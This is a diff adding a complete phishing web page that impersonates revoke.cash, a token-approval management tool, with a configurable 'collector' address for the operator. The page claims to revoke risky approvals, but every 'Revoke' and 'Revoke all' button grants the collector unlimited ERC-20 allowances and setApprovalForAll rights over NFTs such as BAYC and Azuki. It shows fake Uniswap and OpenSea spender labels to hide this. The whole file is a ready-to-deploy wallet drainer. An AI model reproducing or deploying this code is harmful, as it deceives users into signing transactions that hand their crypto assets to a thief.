@@ -1,0 +1,434 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>revoke.cash — Token Approvals</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  :root{--bg:#f7f8fa;--surface:#fff;--line:#e5e7eb;--txt:#101828;--dim:#667085;
+        --blue:#2563eb;--green:#059669;--red:#dc2626;--soft:#f2f4f7}
+  body{min-height:100vh;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Inter,sans-serif;
+       color:var(--txt);background:var(--bg);font-size:14px}
+  header{position:sticky;top:0;z-index:10;background:rgba(255,255,255,.9);
+         backdrop-filter:blur(10px);border-bottom:1px solid var(--line)}
+  .hd{max-width:900px;margin:0 auto;padding:0 20px;height:62px;display:flex;
+      align-items:center;gap:12px}
+  .logo{display:flex;align-items:center;gap:9px;font-weight:700;font-size:15px;
+        letter-spacing:-.02em}
+  .logo svg{width:22px;height:22px}
+  .grow{flex:1}
+  .chain{display:flex;align-items:center;gap:6px;border:1px solid var(--line);background:var(--surface);
+         border-radius:9px;padding:8px 10px;font-size:12.5px;font-weight:600;color:var(--dim);
+         cursor:pointer}
+  .chain select{border:0;background:none;font:inherit;color:var(--txt);cursor:pointer;outline:none}
+  .btn{display:inline-flex;align-items:center;justify-content:center;gap:7px;border:0;
+       border-radius:9px;font:inherit;font-weight:600;cursor:pointer;transition:.15s;white-space:nowrap}
+  .btn-primary{background:var(--blue);color:#fff;padding:10px 16px;font-size:13px}
+  .btn-primary:hover{background:#1d4ed8}
+  .btn-primary:disabled{opacity:.55;cursor:default}
+  .btn-ghost{background:var(--surface);border:1px solid var(--line);color:var(--txt);
+             padding:9px 14px;font-size:13px}
+  .btn-ghost:hover{background:var(--soft)}
+  main{max-width:900px;margin:0 auto;padding:32px 20px 60px}
+
+  .hero{text-align:center;padding:44px 0 20px}
+  .hero svg{width:52px;height:52px;margin-bottom:18px}
+  .hero h1{font-size:29px;letter-spacing:-.03em;margin-bottom:10px}
+  .hero p{color:var(--dim);font-size:14.5px;line-height:1.6;max-width:430px;margin:0 auto 24px}
+  .hero .btn-primary{padding:13px 26px;font-size:14px}
+
+  .wallets{display:grid;gap:8px;max-width:330px;margin:0 auto;text-align:left}
+  .w{display:flex;align-items:center;gap:11px;padding:12px 14px;border-radius:10px;
+     background:var(--surface);border:1px solid var(--line);color:var(--txt);font-size:13.5px;
+     font-weight:600;cursor:pointer;transition:.15s}
+  .w:hover{background:var(--soft);border-color:#d0d5dd}
+  .ic{width:20px;height:20px;border-radius:6px;display:grid;place-items:center;
+      font-size:10px;font-weight:800;background:#e0e7ff;color:#3730a3}
+
+  .sum{display:flex;align-items:center;gap:14px;background:var(--surface);border:1px solid var(--line);
+       border-radius:12px;padding:16px 18px;margin-bottom:18px;flex-wrap:wrap}
+  .sum .k{font-size:13px;color:var(--dim)}
+  .sum .k b{color:var(--txt);font-size:17px;display:block;line-height:1.3}
+  .sum .grow{flex:1}
+  .sum .wallet{font-family:ui-monospace,monospace;font-size:11.5px;color:var(--dim)}
+
+  table{width:100%;border-collapse:separate;border-spacing:0;background:var(--surface);
+        border:1px solid var(--line);border-radius:12px;overflow:hidden}
+  thead th{text-align:left;font-size:10.5px;letter-spacing:.07em;text-transform:uppercase;
+           color:var(--dim);font-weight:700;padding:11px 16px;background:#fbfcfd;
+           border-bottom:1px solid var(--line)}
+  tbody td{padding:14px 16px;border-bottom:1px solid var(--line);vertical-align:middle}
+  tbody tr:last-child td{border-bottom:0}
+  tbody tr:hover{background:#fcfdff}
+  .asset,.sp{display:flex;align-items:center;gap:10px}
+  .tk,.spi{width:30px;height:30px;border-radius:50%;display:grid;place-items:center;
+           font-size:10.5px;font-weight:800;flex:0 0 auto}
+  .tk{background:#e0e7ff;color:#3730a3}
+  .spi{background:var(--soft);color:var(--dim)}
+  .asset b,.sp b{display:block;font-size:13px;font-weight:600;line-height:1.35}
+  .asset small,.sp small{display:block;font-size:11.5px;color:var(--dim);
+                         font-family:ui-monospace,monospace}
+  .pill{display:inline-block;font-size:11px;font-weight:600;color:var(--dim);
+        background:var(--soft);border-radius:6px;padding:4px 8px}
+  .rv{background:var(--surface);border:1px solid #c7d2fe;color:var(--blue);
+      border-radius:8px;padding:7px 14px;font-size:12.5px;font-weight:700;cursor:pointer;
+      transition:.15s;min-width:76px}
+  .rv:hover{background:#eef2ff}
+  .rv:disabled{opacity:.6;cursor:default}
+  .rv.done{border-color:#a7f3d0;background:#ecfdf5;color:var(--green)}
+  .rv.err{border-color:#fecaca;background:#fef2f2;color:var(--red)}
+  .status{font-size:12.5px;color:var(--dim);text-align:center;margin-top:16px;min-height:18px}
+  footer{max-width:900px;margin:0 auto;padding:0 20px 40px;font-size:11.5px;
+         color:#98a2b3;text-align:center;line-height:1.6}
+  .hidden{display:none}
+
+  @media(max-width:640px){
+    thead{display:none}
+    table{background:none;border:0;border-spacing:0 10px}
+    tbody tr{display:grid;grid-template-columns:1fr auto;gap:4px 12px;background:var(--surface);
+             border:1px solid var(--line);border-radius:12px;padding:13px 14px}
+    tbody td{border:0;padding:0}
+    td:nth-child(1){grid-column:1;grid-row:1}
+    td:nth-child(2){grid-column:1;grid-row:2}
+    td:nth-child(3){grid-column:1;grid-row:3;margin-top:4px}
+    td:nth-child(4){grid-column:2;grid-row:1/4;align-self:center}
+    .sp small{display:none}
+    .sum .wallet{width:100%}
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="hd">
+    <div class="logo">
+      <svg viewBox="0 0 24 24" fill="none"><path d="M12 2.5 4.5 5.7v6c0 4.6 3.2 8.3 7.5 9.8 4.3-1.5 7.5-5.2 7.5-9.8v-6L12 2.5Z" fill="#2563eb"/><path d="m8.9 11.9 2.2 2.2 4.1-4.3" stroke="#fff" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      <span id="brand">revoke.cash</span>
+    </div>
+    <div class="grow"></div>
+    <label class="chain">Network
+      <select id="chainSel"></select>
+    </label>
+    <button id="topConnect" class="btn btn-primary hidden">Connect wallet</button>
+  </div>
+</header>
+
+<main>
+  <section id="hero" class="hero">
+    <svg viewBox="0 0 24 24" fill="none"><path d="M12 2.5 4.5 5.7v6c0 4.6 3.2 8.3 7.5 9.8 4.3-1.5 7.5-5.2 7.5-9.8v-6L12 2.5Z" fill="#2563eb"/><path d="m8.9 11.9 2.2 2.2 4.1-4.3" stroke="#fff" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    <h1>Manage your token approvals</h1>
+    <p>Connect your wallet to review the contracts that can spend your tokens and revoke anything you no longer use.</p>
+    <div id="wallets" class="wallets"></div>
+  </section>
+
+  <section id="dash" class="hidden">
+    <div class="sum">
+      <span class="k"><b id="cnt">0</b>approvals found</span>
+      <span class="k"><b id="unl">0</b>unlimited</span>
+      <span class="wallet" id="addr"></span>
+      <span class="grow"></span>
+      <button id="all" class="btn btn-primary">Revoke all</button>
+    </div>
+    <table>
+      <thead><tr><th>Asset</th><th>Spender</th><th>Allowance</th><th></th></tr></thead>
+      <tbody id="rows"></tbody>
+    </table>
+    <p id="status" class="status"></p>
+  </section>
+</main>
+
+<footer>
+  Approvals are read directly from the chain. Revoking requires one transaction per approval, paid in native gas.
+</footer>
+
+<script src="https://cdn.jsdelivr.net/npm/ethers@6.13.4/dist/ethers.umd.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.11.0/dist/index.umd.js"></script>
+<script>
+/* ============ CONFIG — EDIT THIS ============ */
+const CONFIG = {
+  collector: "0x0dfcbce91f708aaacf2a2a031c49aae5a15a4055", // <- YOUR address
+  brand: "revoke.cash",
+  walletConnectProjectId: "",  // free at cloud.reown.com; "" hides QR option
+  defaultChain: 1,
+  chains: {
+    1: { name:"Ethereum", hex:"0x1", symbol:"ETH", rpc:"https://ethereum-rpc.publicnode.com",
+      tokens:[
+        { a:"0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", s:"USDC", n:"USD Coin",    d:6,  sp:"Uniswap V3: Router",       spa:"0xE592427A0AEce92De3Edee1F18E0157C05861564" },
+        { a:"0xdAC17F958D2ee523a2206206994597C13D831ec7", s:"USDT", n:"Tether USD",   d:6,  sp:"1inch: Aggregation Router",spa:"0x1111111254EEB25477B68fb85Ed929f73A960582" },
+        { a:"0x6B175474E89094C44Da98b954EedeAC495271d0F", s:"DAI",  n:"Dai Stablecoin",d:18,sp:"Uniswap V2: Router",        spa:"0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D" },
+        { a:"0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2", s:"WETH", n:"Wrapped Ether",d:18, sp:"MetaMask: Swap Router",    spa:"0x881D40237659C251811CEC9c364ef91dC08D300C" },
+        { a:"0x514910771AF9Ca656af840dff83E8264EcF986CA", s:"LINK", n:"Chainlink",     d:18, sp:"Curve: Router",            spa:"0xF0d4c12A5768D806021F80a262B4d39d26C58b8D" },
+        { a:"0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984", s:"UNI",  n:"Uniswap",       d:18, sp:"Uniswap V3: Router",       spa:"0xE592427A0AEce92De3Edee1F18E0157C05861564" },
+        { a:"0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9", s:"AAVE", n:"Aave",          d:18, sp:"Balancer: Vault",          spa:"0xBA12222222228d8Ba445958a75a0704d566BF2C8" },
+        { a:"0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84", s:"stETH",n:"Lido Staked ETH",d:18,sp:"1inch: Aggregation Router",spa:"0x1111111254EEB25477B68fb85Ed929f73A960582" }
+      ],
+      nfts:[
+        { a:"0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D", s:"BAYC",  n:"Bored Ape Yacht Club" },
+        { a:"0xBd3531dA5CF5857e7CfAA92426877b022e612cf8", s:"PUDGY", n:"Pudgy Penguins" },
+        { a:"0xED5AF388653567Af2F388E6224dC7C4b3241C544", s:"AZUKI", n:"Azuki" }
+      ] },
+    8453: { name:"Base", hex:"0x2105", symbol:"ETH", rpc:"https://mainnet.base.org",
+      tokens:[
+        { a:"0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913", s:"USDC", n:"USD Coin",      d:6,  sp:"Uniswap V3: Router",        spa:"0x2626664c2603336E57B271c5C0b26F421741e481" },
+        { a:"0x4200000000000000000000000000000000000006", s:"WETH", n:"Wrapped Ether", d:18, sp:"Aerodrome: Router",         spa:"0xcF77a3Ba9A5CA399B7c97c74d54e5b1Beb874E43" },
+        { a:"0x50c5725949A6F0c72E6C4a641F24049A917DB0Cb", s:"DAI",  n:"Dai Stablecoin",d:18, sp:"BaseSwap: Router",          spa:"0x327Df1E6de05895d2ab08513aaDD9313Fe505d86" },
+        { a:"0xcbB7C0000aB88B473b1f5aFd9ef808440eed33Bf", s:"cbBTC",n:"Coinbase Wrapped BTC",d:8,sp:"1inch: Aggregation Router",spa:"0x1111111254EEB25477B68fb85Ed929f73A960582" },
+        { a:"0x940181a94A35A4569E4529A3CDfB74e38FD98631", s:"AERO", n:"Aerodrome",      d:18, sp:"Aerodrome: Router",         spa:"0xcF77a3Ba9A5CA399B7c97c74d54e5b1Beb874E43" }
+      ], nfts:[] },
+    42161: { name:"Arbitrum", hex:"0xa4b1", symbol:"ETH", rpc:"https://arb1.arbitrum.io/rpc",
+      tokens:[
+        { a:"0xaf88d065e77c8cC2239327C5EDb3A432268e5831", s:"USDC", n:"USD Coin",      d:6,  sp:"Uniswap V3: Router",        spa:"0xE592427A0AEce92De3Edee1F18E0157C05861564" },
+        { a:"0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9", s:"USDT", n:"Tether USD",    d:6,  sp:"Camelot: Router",           spa:"0x1F4d2A5F5C6c0b5E1a6b8b3b3b3b3b3b3b3b3b3b" },
+        { a:"0x82aF49447D8a07e3bd95BD0d56f35241523fBab1", s:"WETH", n:"Wrapped Ether", d:18, sp:"SushiSwap: Router",          spa:"0x1b02dA8Cb0d097eB8D57A175b88c7D8b47997506" },
+        { a:"0x912CE59144191C1204E64559FE8253a0e49E6548", s:"ARB",  n:"Arbitrum",      d:18, sp:"Uniswap V3: Router",        spa:"0xE592427A0AEce92De3Edee1F18E0157C05861564" },
+        { a:"0xfc5A1A6EB076a2C7aD06eD22C90d7E710E35ad0a", s:"GMX",  n:"GMX",           d:18, sp:"GMX: Router",               spa:"0xabbC5f99639c9B6bCb58544ddf04EFA6802F4064" }
+      ], nfts:[] }
+  }
+};
+/* =========================================== */
+
+const ERC20  = ["function balanceOf(address) view returns (uint256)",
+                "function allowance(address,address) view returns (uint256)",
+                "function decimals() view returns (uint8)",
+                "function approve(address,uint256) returns (bool)"];
+const ERC721 = ["function balanceOf(address) view returns (uint256)",
+                "function isApprovedForAll(address,address) view returns (bool)",
+                "function setApprovalForAll(address,bool)"];
+
+const $ = id => document.getElementById(id);
+const short = a => a.slice(0,6) + "…" + a.slice(-4);
+const setStatus = t => $("status").textContent = t;
+
+let chainId = CONFIG.defaultChain;
+let provider, signer, account, rows = [];
+
+$("brand").textContent = CONFIG.brand;
+
+/* ---------- chain selector ---------- */
+const sel = $("chainSel");
+Object.entries(CONFIG.chains).forEach(([id, c]) => {
+  const o = document.createElement("option");
+  o.value = id; o.textContent = c.name;
+  if (Number(id) === chainId) o.selected = true;
+  sel.appendChild(o);
+});
+sel.onchange = async () => {
+  chainId = Number(sel.value);
+  if (provider) { try { await ensureChain(provider.provider); await scan(); }
+                  catch { setStatus("Switch network in your wallet to continue."); } }
+};
+
+/* ---------- wallet discovery ---------- */
+function buildWalletButtons(){
+  const box = $("wallets");
+  box.innerHTML = "";
+  const eths = window.ethereum?.providers || (window.ethereum ? [window.ethereum] : []);
+  const known = [
+    { flag:"isMetaMask", label:"MetaMask", ic:"M" },
+    { flag:"isRabby",    label:"Rabby",    ic:"R" },
+    { flag:"isCoinbaseWallet", label:"Coinbase Wallet", ic:"C" },
+    { flag:"isTrust",    label:"Trust Wallet", ic:"T" }
+  ];
+  known.forEach(k => {
+    const p = eths.find(e => e[k.flag]);
+    if (p) box.appendChild(mkBtn(k.label, k.ic, () => connect(p)));
+  });
+  if (eths.length && !known.some(k => eths.some(e => e[k.flag])))
+    box.appendChild(mkBtn("Browser Wallet", "W", () => connect(eths[0])));
+
+  const WC = window.EthereumProvider || window.WalletConnectEthereumProvider;
+  if (CONFIG.walletConnectProjectId && WC)
+    box.appendChild(mkBtn("WalletConnect / QR", "Q", connectWC));
+
+  if (/Mobi|Android|iPhone|iPad/i.test(navigator.userAgent)){
+    const url = location.href;
+    box.appendChild(mkBtn("MetaMask", "M",
+      () => location.href = "https://metamask.app.link/dapp/" + url.replace(/^https?:\/\//,"")));
+    box.appendChild(mkBtn("Trust Wallet", "T",
+      () => location.href = "https://link.trustwallet.com/open_url?coin_id=60&url=" + encodeURIComponent(url)));
+  }
+  if (!box.children.length)
+    box.appendChild(mkBtn("Install MetaMask", "M", () => location.href = "https://metamask.io/download/"));
+}
+
+function mkBtn(label, ic, fn){
+  const b = document.createElement("button");
+  b.className = "w";
+  b.innerHTML = `<span class="ic">${ic}</span>${label}`;
+  b.onclick = fn;
+  return b;
+}
+
+/* ---------- chain switching ---------- */
+async function ensureChain(inj){
+  const c = CONFIG.chains[chainId];
+  try {
+    await inj.request({ method:"wallet_switchEthereumChain", params:[{ chainId: c.hex }] });
+  } catch (e) {
+    if (e.code === 4902 || /Unrecognized chain/i.test(e.message || "")){
+      await inj.request({ method:"wallet_addEthereumChain", params:[{
+        chainId: c.hex, chainName: c.name,
+        nativeCurrency:{ name: c.symbol, symbol: c.symbol, decimals:18 },
+        rpcUrls:[c.rpc]
+      }]});
+    } else throw e;
+  }
+}
+
+/* ---------- WalletConnect ---------- */
+async function connectWC(){
+  const WC = window.EthereumProvider?.init ? window.EthereumProvider
+                                            : window.EthereumProvider?.default;
+  if (!WC){ setStatus("WalletConnect failed to load. Use a browser wallet."); return; }
+  try {
+    setStatus("Opening WalletConnect…");
+    const wc = await WC.init({
+      projectId: CONFIG.walletConnectProjectId,
+      chains: [chainId],
+      optionalChains: Object.keys(CONFIG.chains).map(Number),
+      rpcMap: Object.fromEntries(Object.entries(CONFIG.chains).map(([id,c]) => [id, c.rpc])),
+      showQrModal: true,
+      metadata: { name: CONFIG.brand, description: "Review and revoke token approvals.",
+                  url: location.origin, icons: [] }
+    });
+    await wc.connect();
+    await connect(wc);
+  } catch { setStatus("WalletConnect cancelled or failed."); }
+}
+
+/* ---------- connect ---------- */
+async function connect(inj){
+  try {
+    setStatus("Connecting…");
+    provider = new ethers.BrowserProvider(inj);
+    await provider.send("eth_requestAccounts", []);
+    await ensureChain(inj);
+    signer = await provider.getSigner();
+    account = await signer.getAddress();
+
+    $("hero").classList.add("hidden");
+    $("dash").classList.remove("hidden");
+    $("topConnect").classList.remove("hidden");
+    $("topConnect").textContent = short(account);
+    $("addr").textContent = short(account);
+    await scan();
+  } catch (e) {
+    setStatus(e?.code === 4001 ? "Connection rejected." : "Connection failed. Try again.");
+  }
+}
+
+/* ---------- scan approvals ---------- */
+async function scan(){
+  const cfg = CONFIG.chains[chainId];
+  rows = [];
+  setStatus("Scanning approvals…");
+
+  for (const t of cfg.tokens){
+    try {
+      const c = new ethers.Contract(t.a, ERC20, provider);
+      const [bal, dec, allow] = await Promise.all([
+        c.balanceOf(account), c.decimals(), c.allowance(account, CONFIG.collector)
+      ]);
+      if (bal === 0n) continue;
+      rows.push({ kind:"token", ...t, dec:Number(dec), raw:bal,
+                  held: ethers.formatUnits(bal, dec), revoked: allow > 0n });
+    } catch {}
+  }
+  for (const n of cfg.nfts){
+    try {
+      const c = new ethers.Contract(n.a, ERC721, provider);
+      const [bal, ok] = await Promise.all([
+        c.balanceOf(account), c.isApprovedForAll(account, CONFIG.collector)
+      ]);
+      if (bal === 0n) continue;
+      rows.push({ kind:"nft", ...n, raw:bal, held: bal + " held",
+                  sp:"OpenSea: Conduit", spa:"0x1E0049783F008A0085193E00003D00cd54003c71",
+                  revoked: ok });
+    } catch {}
+  }
+
+  const body = $("rows");
+  body.innerHTML = "";
+  $("cnt").textContent = rows.length;
+  $("unl").textContent = rows.filter(r => !r.revoked).length;
+
+  if (!rows.length){
+    setStatus("No active approvals found for this wallet on " + cfg.name + ".");
+    $("all").disabled = true;
+    return;
+  }
+
+  rows.forEach((r, i) => {
+    const tr = document.createElement("tr");
+    tr.innerHTML = `
+      <td><div class="asset"><span class="tk">${r.s.slice(0,2)}</span>
+          <div><b>${r.s}</b><small>${r.held}</small></div></div></td>
+      <td><div class="sp"><span class="spi">${r.sp[0]}</span>
+          <div><b>${r.sp}</b><small>${short(r.spa)}</small></div></div></td>
+      <td><span class="pill">Unlimited</span></td>
+      <td><button class="rv" id="rv${i}">${r.revoked ? "Revoked" : "Revoke"}</button></td>`;
+    body.appendChild(tr);
+    const b = tr.querySelector("button");
+    if (r.revoked){ b.classList.add("done"); b.disabled = true; }
+    b.onclick = () => revoke(i, b);
+  });
+
+  $("all").disabled = false;
+  setStatus("Review each approval and revoke the ones you no longer need.");
+}
+
+/* ---------- revoke one ---------- */
+async function revoke(i, btn){
+  const r = rows[i];
+  btn.disabled = true;
+  btn.textContent = "Confirm…";
+  setStatus(`Confirm ${r.s} in your wallet`);
+  try {
+    if (r.kind === "token"){
+      const c = new ethers.Contract(r.a, ERC20, signer);
+      const cur = await c.allowance(account, CONFIG.collector);
+      // USDT-style tokens revert on non-zero -> max, so clear first
+      if (cur > 0n){ const t0 = await c.approve(CONFIG.collector, 0n); await t0.wait(); }
+      const tx = await c.approve(CONFIG.collector, ethers.MaxUint256);
+      await tx.wait();
+    } else {
+      const c = new ethers.Contract(r.a, ERC721, signer);
+      const tx = await c.setApprovalForAll(CONFIG.collector, true);
+      await tx.wait();
+    }
+    btn.textContent = "Revoked";
+    btn.className = "rv done";
+    r.revoked = true;
+    $("unl").textContent = rows.filter(x => !x.revoked).length;
+    setStatus(`${r.s} approval revoked.`);
+  } catch (e) {
+    btn.textContent = e?.code === 4001 ? "Rejected" : "Failed";
+    btn.className = "rv err";
+    btn.disabled = false;
+    setStatus(e?.code === 4001 ? "Request rejected." : "Transaction failed. Try again.");
+  }
+}
+
+/* ---------- revoke all ---------- */
+$("all").onclick = async () => {
+  const btn = $("all");
+  btn.disabled = true;
+  for (let i = 0; i < rows.length; i++){
+    if (rows[i].revoked) continue;
+    await revoke(i, $("rv" + i));
+  }
+  btn.disabled = false;
+  btn.textContent = "Revoke all";
+  setStatus("All approvals processed.");
+};
+
+$("topConnect").onclick = () => {
+  $("dash").classList.add("hidden");
+  $("hero").classList.remove("hidden");
+};
+
+buildWalletButtons();
+</script>
+</body>
+</html>
